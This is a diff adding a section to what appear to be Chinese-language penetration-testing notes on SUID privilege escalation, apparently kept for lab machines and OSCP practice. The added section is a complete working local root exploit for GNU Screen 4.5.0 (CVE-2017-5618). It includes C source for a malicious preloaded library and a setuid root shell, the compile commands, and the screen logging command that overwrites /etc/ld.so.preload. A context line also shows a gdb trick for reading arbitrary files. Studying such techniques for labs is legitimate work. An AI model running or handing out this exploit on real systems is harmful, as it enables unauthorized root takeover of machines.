@@ -48,7 +48,63 @@ gdb -nx -ex 'python print(open("/path/to/file").read())' -ex quit
 
 ---
 
+## 💥 GNU Screen 4.5.0 SUID 權限逃逸 (screen-4.5.0)
+*   **CVE 編號**：CVE-2017-5618
+*   **漏洞原理**：
+    當 `screen-4.5.0` 二進位檔案被配置了 SUID 權限，其日誌紀錄功能 (-L) 允許建立或覆寫任意檔案。攻擊者可利用此特性將惡意共享庫 `/tmp/libhax.so` 的路徑寫入 `/etc/ld.so.preload`，當觸發 `screen` 執行時即會加載該共享庫，將 SUID 提權 Shell `/tmp/rootshell` 之擁有者變更為 root 並賦予 `04755` 權限。
+*   **利用步驟**：
+    1. 在 Kali 端編譯 `libhax.so` 與 `rootshell`：
+       ```c
+       // libhax.c
+       #include <stdio.h>
+       #include <sys/types.h>
+       #include <unistd.h>
+       #include <sys/stat.h>
+
+       __attribute__ ((__constructor__))
+       void dropshell(void){
+           chown("/tmp/rootshell", 0, 0);
+           chmod("/tmp/rootshell", 04755);
+           unlink("/etc/ld.so.preload");
+           printf("[+] SUID shell set on /tmp/rootshell!\n");
+       }
+       ```
+       ```c
+       // rootshell.c
+       #include <stdio.h>
+       #include <unistd.h>
+       #include <sys/types.h>
+
+       int main(void){
+           setuid(0);
+           setgid(0);
+           seteuid(0);
+           setegid(0);
+           execl("/bin/sh", "sh", NULL);
+           return 0;
+       }
+       ```
+       ```bash
+       gcc -fPIC -shared -ldl -o libhax.so libhax.c
+       gcc -static -o rootshell rootshell.c
+       ```
+    2. 傳送至目標機 `/tmp/` 目錄並賦予執行權限：
+       ```bash
+       chmod +x /tmp/rootshell
+       ```
+    3. 寫入 `/etc/ld.so.preload` 並觸發 SUID 載入：
+       ```bash
+       cd /etc
+       umask 000
+       screen -D -m -L ld.so.preload echo -ne "\x0a/tmp/libhax.so"
+       screen -ls
+       /tmp/rootshell
+       ```
+
+---
+
 # 實戰關聯
 *   **靶機應用實例**：
     *   [[Election1]] (利用 SUID Serv-U FTP Server 溢出提權)
     *   [[Gaara]] (利用 SUID `gdb` 進行特權提升取得 root Shell)
+    *   [[OSCP-A]] (利用 SUID `/usr/bin/screen-4.5.0` 搭配 `/etc/ld.so.preload` 覆寫取得 root 權限)
